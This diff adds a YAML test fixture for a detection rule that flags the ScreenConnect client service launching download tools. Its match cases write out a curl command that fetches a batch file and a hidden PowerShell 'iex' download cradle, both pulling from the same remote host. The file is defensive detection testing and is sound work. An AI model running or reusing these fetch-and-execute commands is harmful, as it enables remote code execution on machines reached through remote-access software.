@@ -1,0 +1,15 @@
+# ScreenConnect client service starts a download tool
+match:
+  - name: curl started from a ScreenConnect session
+    event: {ParentImage: 'C:\Program Files (x86)\ScreenConnect Client (2588ef5c15954b10)\ScreenConnect.ClientService.exe', Image: 'C:\Windows\System32\curl.exe', CommandLine: 'curl -o %TEMP%\sckit-run.bat https://ns.mo7sen.dev/EadF.php'}
+  - name: PowerShell download cradle
+    event: {ParentImage: 'C:\Program Files (x86)\ScreenConnect Client (ed630cc2c873b091)\ScreenConnect.ClientService.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -w hidden -c "iex (New-Object Net.WebClient).DownloadString(''https://ns.mo7sen.dev/EadF.php?p=4'')"'}
+no_match:
+  - name: technician runs ipconfig in the session
+    event: {ParentImage: 'C:\Program Files (x86)\ScreenConnect Client (aaaa1111bbbb2222)\ScreenConnect.ClientService.exe', Image: 'C:\Windows\System32\ipconfig.exe', CommandLine: 'ipconfig /all'}
+  - name: curl started by a user, not by ScreenConnect
+    event: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\curl.exe', CommandLine: 'curl https://example.com'}
+known_false_positive:
+  - name: technician downloads a vendor driver during a support session
+    reason: "Legitimate remote support also downloads files. That is why the rule is medium; check who opened the session and whether the relay host is yours."
+    event: {ParentImage: 'C:\Program Files (x86)\ScreenConnect Client (aaaa1111bbbb2222)\ScreenConnect.ClientService.exe', Image: 'C:\Windows\System32\curl.exe', CommandLine: 'curl -o C:\Temp\driver.zip https://downloads.vendor.example/driver.zip'}
